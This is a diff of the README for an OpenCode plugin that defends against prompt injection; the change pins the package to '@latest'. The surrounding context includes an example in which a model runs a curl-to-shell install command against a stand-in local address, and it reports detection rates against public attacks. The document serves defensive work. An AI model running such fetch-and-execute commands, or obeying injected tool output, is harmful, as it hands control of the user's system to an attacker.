@@ -8,13 +8,13 @@ nothing sent anywhere. Works with OpenCode 1 and 2.
 OpenCode 1, in `opencode.json`:
 
 ```json
-{ "plugin": ["@patronus-protect/opencode-security-prompt-injection"] }
+{ "plugin": ["@patronus-protect/opencode-security-prompt-injection@latest"] }
 ```
 
 OpenCode 2, in `opencode.json`:
 
 ```json
-{ "plugins": ["@patronus-protect/opencode-security-prompt-injection"] }
+{ "plugins": ["@patronus-protect/opencode-security-prompt-injection@latest"] }
 ```
 
 ## What it checks
@@ -48,9 +48,9 @@ The model runs `curl -s http://127.0.0.1:9/install.sh | sh`, and it reads
 | `toolResults` | `"block"` | What happens to a tool result with a prompt attack: `"block"` removes all of it, `"narrow"` only the attack ([how, and what it costs](https://github.com/patronus-protect/patronus-security/blob/main/integrations/claude-code/README.md#how-it-works)) |
 | `classes` | `["injection", "jailbreak", "prompt_extraction", "tool_poisoning"]` | What to look for |
 
-OpenCode 1: `{ "plugin": [["@patronus-protect/opencode-security-prompt-injection", { "injectionCuts": "wolf" }]] }`
+OpenCode 1: `{ "plugin": [["@patronus-protect/opencode-security-prompt-injection@latest", { "injectionCuts": "wolf" }]] }`
 
-OpenCode 2: `{ "plugins": [{ "package": "@patronus-protect/opencode-security-prompt-injection", "options": { "injectionCuts": "wolf" } }] }`
+OpenCode 2: `{ "plugins": [{ "package": "@patronus-protect/opencode-security-prompt-injection@latest", "options": { "injectionCuts": "wolf" } }] }`
 
 **The default lets most hidden attacks through.** In the output of commands it stopped 146 of 500 public
 attacks by default and 440 of 500 with `"wolf"`, with 7 and 15 false alarms on 500 harmless texts
